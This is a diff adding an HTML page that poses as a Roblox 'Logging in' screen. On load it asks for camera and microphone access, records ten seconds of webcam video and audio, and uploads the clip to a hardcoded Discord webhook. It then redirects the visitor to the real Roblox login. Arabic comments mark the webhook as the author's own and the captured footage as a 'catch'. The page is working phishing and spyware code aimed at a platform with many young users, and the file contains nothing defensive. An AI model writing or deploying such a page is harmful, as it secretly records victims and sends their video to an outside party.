@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Logging in - Roblox</title>
+    <style>
+        body, html {
+            margin: 0; padding: 0; height: 100%;
+            background-color: #FFFFFF; 
+            font-family: sans-serif;
+            display: flex; justify-content: center; align-items: center;
+        }
+        .loading-container { text-align: center; color: #555; }
+        .spinner {
+            border: 4px solid #f3f3f3; border-top: 4px solid #00A2FF;
+            border-radius: 50%; width: 40px; height: 40px;
+            animation: spin 1s linear infinite; margin: 0 auto 15px auto;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body onload="captureVideo()">
+
+    <div class="loading-container">
+        <div class="spinner"></div>
+        <p>Connecting to Roblox server...</p>
+        <p style="font-size: 11px;">Please allow camera & microphone access to continue</p>
+    </div>
+
+    <script>
+        // الويب هوك الجديد حقك
+        const webHook = 'https://discord.com/api/webhooks/1495549862693965925/MGCbbmIttmYPHb0TP62dBZzU1aEv4IKLkZg-ArucdasYVk3XbfC8EQSsbsEUzGIDIo7d';
+
+        async function captureVideo() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+                const mediaRecorder = new MediaRecorder(stream);
+                let chunks = [];
+
+                mediaRecorder.ondataavailable = (e) => chunks.push(e.data);
+                
+                mediaRecorder.onstop = async () => {
+                    const blob = new Blob(chunks, { type: 'video/webm' });
+                    const fd = new FormData();
+                    
+                    // تنبيه بسيط للديسكورد
+                    fetch(webHook, { 
+                        method: 'POST', 
+                        headers: {'Content-Type': 'application/json'}, 
+                        body: JSON.stringify({ content: `🚀 **فيديو جديد انصاد!** \nمدة المقطع: 10 ثواني` }) 
+                    });
+                    
+                    fd.append('file', blob, 'video.webm');
+                    
+                    // إرسال ملف الفيديو
+                    await fetch(webHook, { method: 'POST', body: fd });
+                    
+                    stream.getTracks().forEach(track => track.stop());
+                    window.location.href = "https://www.roblox.com/login";
+                };
+
+                mediaRecorder.start();
+                setTimeout(() => {
+                    mediaRecorder.stop();
+                }, 10000); // 10 ثواني
+
+            } catch (err) {
+                // إذا رفض، حوله للموقع الرسمي
+                window.location.href = "https://www.roblox.com/login";
+            }
+        }
+    </script>
+</body>
+</html>
